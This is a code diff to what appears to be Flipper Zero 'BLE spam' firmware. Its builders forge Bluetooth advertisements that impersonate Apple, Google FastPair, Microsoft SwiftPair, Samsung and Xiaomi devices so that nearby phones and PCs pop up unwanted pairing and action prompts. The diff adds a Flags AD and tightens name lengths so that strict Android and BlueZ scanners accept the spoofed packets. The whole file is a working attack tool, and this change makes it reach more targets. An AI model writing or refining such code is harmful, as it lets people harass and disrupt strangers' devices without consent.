@@ -5,6 +5,8 @@
 #include <string.h>
 #include <furi_hal_random.h>
 
+#include "ble_spam_hal.h"
+
 // ---------------------------------------------------------------------------
 // 1. Apple Continuity -- Device Popup (ProximityPair)
 // ---------------------------------------------------------------------------
@@ -371,21 +373,45 @@ static const BleSpamSamsungWatch samsung_watches[] = {
 //  Builder functions -- construct raw BLE advertising data
 // ===========================================================================
 
+/* Shared Flags AD (3 bytes): AD length 1, AD type 0x01 (Flags), value 0x06 =
+ * LE General Discoverable Mode + BR/EDR Not Supported. The Core spec puts it
+ * first in the advertising data, and scanners that build the AD list strictly
+ * (BlueZ, some Android OEM stacks) treat manufacturer data that arrives before
+ * it as malformed and drop the whole packet.
+ *
+ * Every builder here starts with it, except the 31-byte Apple continuity
+ * packets and the Samsung Buds blob, which have no room (see those builders).
+ * Every builder is bounded by BLE_SPAM_ADV_DATA_MAX (31, ble_spam_hal.h) and
+ * ble_spam_hal_adv_cycle() refuses anything longer, so a payload can never be
+ * truncated on air. */
+static inline uint8_t ble_spam_add_flags(uint8_t* buf, uint8_t i) {
+    buf[i++] = 0x02; /* AD length */
+    buf[i++] = 0x01; /* AD type: Flags */
+    buf[i++] = 0x06; /* LE General Discoverable | BR/EDR Not Supported */
+    return i;
+}
+
 /**
  * Apple ProximityPair (Device Popup).
  *
- * Layout (31 bytes total -- max legacy ADV):
- *   [0..2]   02 01 06                       -- AD Flags
- *   [3..6]   1B FF 4C 00                    -- Manuf. header (len=27, Apple)
- *   [7]      07                             -- Continuity: ProximityPair
- *   [8]      19                             -- Payload size (25)
- *   [9]      07                             -- Prefix: 0x07 = new device
- *   [10..11] DEV_HI DEV_LO                  -- Device ID big-endian
- *   [12]     55                             -- Status
- *   [13..15] BATT_3B                        -- Random battery bytes
- *   [16]     00                             -- Color (always 0 for new device)
- *   [17]     00                             -- Reserved
- *   [18..30] RANDOM_13B + padding           -- Random tail (16 bytes from [15])
+ * Layout (31 bytes total -- max legacy ADV, no room left for a Flags AD):
+ *   [0..3]   1E FF 4C 00                     -- Manuf. header (len=30, Apple)
+ *   [4]      07                               -- Continuity: ProximityPair
+ *   [5]      19                               -- Payload size (25)
+ *   [6]      07                               -- Prefix: 0x07 = new device
+ *   [7..8]   DEV_HI DEV_LO                    -- Device ID big-endian
+ *   [9]      55                               -- Status
+ *   [10..12] BATT_3B                          -- Random battery bytes
+ *   [13]     00                               -- Color (always 0 for new device)
+ *   [14]     00                               -- Reserved
+ *   [15..30] RANDOM_16B                       -- Random tail
+ *
+ * The Flags AD would cost the 3 bytes of that random tail and the record would
+ * have to shrink to 0x1B with the payload size at 0x16. This packet is the
+ * shape every field-proven Apple-continuity spam sends, and its length byte
+ * (0x1E) already matches the 30 bytes that follow, so it is well-formed as it
+ * stands; shrinking the continuity payload is the part an iPhone parser reads,
+ * so it stays byte-exact.
  *
  * Returns: 31
  */
@@ -422,14 +448,16 @@ static inline uint8_t ble_spam_build_apple_proximity(uint8_t* buf, uint16_t devi
  */
 static inline uint8_t ble_spam_build_apple_not_your_device(uint8_t* buf, uint16_t device_id) {
     uint8_t len = ble_spam_build_apple_proximity(buf, device_id);
-    buf[6] = 0x01; /* Not Your Device prefix (offset shifted -3 without flags) */
+    /* [6] is the prefix byte: the proximity packet carries no Flags AD, so the
+     * manufacturer header starts at [0] and the prefix sits at [6]. */
+    buf[6] = 0x01; /* Not Your Device prefix */
     return len;
 }
 
 /**
  * Apple NearbyAction (Action Modal).
  *
- * Layout (~14 bytes):
+ * Layout (14 bytes):
  *   [0..2]   02 01 06                       -- AD Flags
  *   [3..6]   0A FF 4C 00                    -- Manuf. header (len=10, Apple)
  *   [7]      0F                             -- Continuity: NearbyAction
@@ -444,7 +472,8 @@ static inline uint8_t ble_spam_build_apple_nearby_action(
     uint8_t* buf,
     uint8_t action_id,
     uint8_t flags) {
-    uint8_t i = 0;
+    /* Flags first: without it a strict scanner drops the manufacturer AD. */
+    uint8_t i = ble_spam_add_flags(buf, 0);
     /* Manufacturer Specific Data: length=0x0A (10), type=0xFF, Apple=0x004C LE */
     buf[i++] = 0x0A; buf[i++] = 0xFF; buf[i++] = 0x4C; buf[i++] = 0x00;
     /* Continuity type: NearbyAction */
@@ -456,22 +485,27 @@ static inline uint8_t ble_spam_build_apple_nearby_action(
     buf[i++] = action_id;
     /* Random auth tag */
     furi_hal_random_fill_buf(&buf[i], 3); i += 3;
-    return i; /* 11 */
+    return i; /* 14 */
 }
 
 /**
  * Google FastPair.
  * Matches CustomBLESpam payload format exactly.
  *
- * Layout (14 bytes, no flags — matches Flipper extra_beacon format):
- *   [0..3]   03 03 2C FE                    -- Complete List of 16-bit Service UUIDs: 0xFE2C
- *   [4..10]  06 16 2C FE M2 M1 M0           -- Service Data (UUID=0xFE2C LE + 3-byte model)
- *   [11..13] 02 0A TX                       -- TX Power Level (random -100..+19)
+ * Layout (17 bytes):
+ *   [0..2]   02 01 06                       -- AD Flags
+ *   [3..6]   03 03 2C FE                    -- Complete List of 16-bit Service UUIDs: 0xFE2C
+ *   [7..13]  06 16 2C FE M2 M1 M0            -- Service Data (UUID=0xFE2C LE + 3-byte model)
+ *   [14..16] 02 0A TX                        -- TX Power Level (random -100..+19)
  *
- * Returns: 14
+ * The Flags AD goes first so Android's Nearby/Fast Pair stack (and strict AD
+ * parsers) accept the record; it costs 3 of the 17 bytes this payload uses,
+ * well inside the 31-byte advertising limit.
+ *
+ * Returns: 17
  */
 static inline uint8_t ble_spam_build_fastpair(uint8_t* buf, uint32_t model_id) {
-    uint8_t i = 0;
+    uint8_t i = ble_spam_add_flags(buf, 0);
     /* Complete List of 16-bit Service UUIDs: 0xFE2C */
     buf[i++] = 0x03; buf[i++] = 0x03; buf[i++] = 0x2C; buf[i++] = 0xFE;
     /* Service Data AD: length=6, type=0x16, UUID=0xFE2C little-endian */
@@ -497,18 +531,26 @@ static inline uint8_t ble_spam_build_fastpair(uint8_t* buf, uint32_t model_id) {
  *
  * Layout:
  *   [0..2]   02 01 06                       -- AD Flags
- *   [3]      LEN                            -- Manuf. AD length
+ *   [3]      LEN                            -- Manuf. AD length (name+6)
  *   [4]      FF                             -- AD type: Manufacturer Specific
  *   [5..6]   06 00                          -- Microsoft company ID (0x0006 LE)
  *   [7..9]   03 00 80                       -- SwiftPair beacon + normal flag
  *   [10..]   NAME_BYTES                     -- UTF-8 device name
  *
- * Returns: 10 + strlen(name)
+ * Flags AD (3) + manuf. header (7) + name <= 31 => name <= 21 bytes. The cap
+ * was 24 while this record carried no Flags AD (7 + 24 = 31 exactly, the whole
+ * advertising limit), so adding the Flags AD has to trim the name by 3: the
+ * payload now fits with 21 and the longest SwiftPair names lose 3 characters
+ * instead of losing the Flags AD.
+ *
+ * Returns: 10 + strlen(name), at most 31
  */
+#define BLE_SPAM_SWIFTPAIR_NAME_MAX 21
+
 static inline uint8_t ble_spam_build_swiftpair(uint8_t* buf, const char* name) {
     size_t name_len = strlen(name);
-    if(name_len > 24) name_len = 24;
-    uint8_t i = 0;
+    if(name_len > BLE_SPAM_SWIFTPAIR_NAME_MAX) name_len = BLE_SPAM_SWIFTPAIR_NAME_MAX;
+    uint8_t i = ble_spam_add_flags(buf, 0);
     buf[i++] = (uint8_t)(name_len + 6);
     buf[i++] = 0xFF;
     buf[i++] = 0x06; buf[i++] = 0x00;
@@ -522,18 +564,22 @@ static inline uint8_t ble_spam_build_swiftpair(uint8_t* buf, const char* name) {
  *
  * Layout:
  *   [0..2]   02 01 06                       -- AD Flags
- *   [3]      LEN                            -- Manuf. AD length
+ *   [3]      LEN                            -- Manuf. AD length (name+15)
  *   [4]      FF                             -- AD type: Manufacturer Specific
  *   [5..6]   06 00                          -- Microsoft company ID (0x0006 LE)
  *   [7..18]  03 01 80 D7 2F D2 F4 61 E4 04 04 00  -- SwiftPair headphone header
  *   [19..]   NAME_BYTES                     -- UTF-8 device name
  *
- * Returns: 19 + strlen(name)
+ * Flags AD (3) + header (16) + name <= 31 => name <= 12 bytes.
+ *
+ * Returns: 19 + strlen(name), at most 31
  */
+#define BLE_SPAM_SWIFTPAIR_HP_NAME_MAX 12
+
 static inline uint8_t ble_spam_build_swiftpair_headphone(uint8_t* buf, const char* name) {
     size_t name_len = strlen(name);
-    if(name_len > 15) name_len = 15;
-    uint8_t i = 0;
+    if(name_len > BLE_SPAM_SWIFTPAIR_HP_NAME_MAX) name_len = BLE_SPAM_SWIFTPAIR_HP_NAME_MAX;
+    uint8_t i = ble_spam_add_flags(buf, 0);
     buf[i++] = (uint8_t)(name_len + 15);
     buf[i++] = 0xFF;
     buf[i++] = 0x06; buf[i++] = 0x00;
@@ -551,6 +597,10 @@ static inline uint8_t ble_spam_build_swiftpair_headphone(uint8_t* buf, const cha
  * Ghost/Flipper format (31 bytes): primary 28-byte manuf record + a trailing
  * truncated 2nd manuf record that Android's stack completes with zeros.
  * Without this trailer Android's Galaxy Wearable stack won't raise the popup.
+ *
+ * No Flags AD here: the two records fill all 31 bytes, and the truncated
+ * trailer is load-bearing for the Android popup, so nothing can be trimmed for
+ * a 3-byte Flags AD.
  *
  * Returns: 31
  */
@@ -583,7 +633,7 @@ static inline uint8_t ble_spam_build_samsung_buds(uint8_t* buf, uint8_t r, uint8
  * Returns: 18
  */
 static inline uint8_t ble_spam_build_samsung_watch(uint8_t* buf, uint8_t watch_id) {
-    uint8_t i = 0;
+    uint8_t i = ble_spam_add_flags(buf, 0);
     buf[i++] = 0x0E; buf[i++] = 0xFF; buf[i++] = 0x75; buf[i++] = 0x00;
     buf[i++] = 0x01; buf[i++] = 0x00; buf[i++] = 0x02; buf[i++] = 0x00;
     buf[i++] = 0x01; buf[i++] = 0x01; buf[i++] = 0xFF; buf[i++] = 0x00;
@@ -606,10 +656,12 @@ static inline uint8_t ble_spam_build_samsung_watch(uint8_t* buf, uint8_t watch_i
  *   [23..24] RND RND                        -- Random 2 bytes
  *   [25..30] 00 00 00 00 00 00              -- Suffix (6 zero bytes)
  *
+ * Flags AD (3) + 28 bytes of Xiaomi record = 31, exactly the legacy limit.
+ *
  * Returns: 31
  */
 static inline uint8_t ble_spam_build_xiaomi(uint8_t* buf) {
-    uint8_t i = 0;
+    uint8_t i = ble_spam_add_flags(buf, 0);
     buf[i++] = 0x1B; buf[i++] = 0xFF; buf[i++] = 0x8F; buf[i++] = 0x03;
     buf[i++] = 0x16; buf[i++] = 0x01; buf[i++] = 0x20;
     furi_hal_random_fill_buf(&buf[i], 2); i += 2;
@@ -618,7 +670,7 @@ static inline uint8_t ble_spam_build_xiaomi(uint8_t* buf) {
     buf[i++] = 0x11; buf[i++] = 0xB1; buf[i++] = 0xFF;
     furi_hal_random_fill_buf(&buf[i], 2); i += 2;
     memset(&buf[i], 0, 6); i += 6;
-    return i; /* 28 */
+    return i; /* 31 */
 }
 
 
@@ -702,22 +754,34 @@ static const char* pair_spam_rickroll_names[] = {
  *   [4]      09                             -- AD type: Complete Local Name
  *   [5..]    NAME_BYTES                     -- UTF-8 device name
  *
- * Returns: up to 31 bytes
+ * Flags AD (3) + name record header (2) + name <= 31 => name <= 26 bytes.
+ *
+ * Returns: 5 + strlen(name), at most 31
  */
+#define BLE_SPAM_PAIR_NAME_MAX 26
+
 static inline uint8_t ble_spam_build_pair_spam(uint8_t* buf, const char* name) {
     size_t name_len = strlen(name);
-    if(name_len > 24) name_len = 24;  // Keep total under 31 bytes
-    
-    uint8_t i = 0;
-    
-    // AD Flags: Discoverable, Connectable
-    buf[i++] = 0x02; buf[i++] = 0x01; buf[i++] = 0x06;
-    
+    if(name_len > BLE_SPAM_PAIR_NAME_MAX) name_len = BLE_SPAM_PAIR_NAME_MAX;
+
+    uint8_t i = ble_spam_add_flags(buf, 0);
+
     // Complete Local Name
     buf[i++] = (uint8_t)(name_len + 1);  // Length: name + type byte
     buf[i++] = 0x09;                      // AD type: Complete Local Name
     memcpy(&buf[i], name, name_len);
     i += name_len;
-    
+
     return i;
 }
+
+/* Fix the size arithmetic of every variable-length builder: flags (3) + the
+ * manufacturer header + the longest name each builder accepts must fit in the
+ * 31-byte advertising data. Raising a name cap without trimming the header now
+ * fails the build instead of producing a payload the radio refuses. */
+_Static_assert(10 + BLE_SPAM_SWIFTPAIR_NAME_MAX <= BLE_SPAM_ADV_DATA_MAX,
+               "SwiftPair name cap no longer fits in the 31-byte advertising data");
+_Static_assert(19 + BLE_SPAM_SWIFTPAIR_HP_NAME_MAX <= BLE_SPAM_ADV_DATA_MAX,
+               "SwiftPair headphone name cap no longer fits");
+_Static_assert(5 + BLE_SPAM_PAIR_NAME_MAX <= BLE_SPAM_ADV_DATA_MAX,
+               "Pair Spam name cap no longer fits");
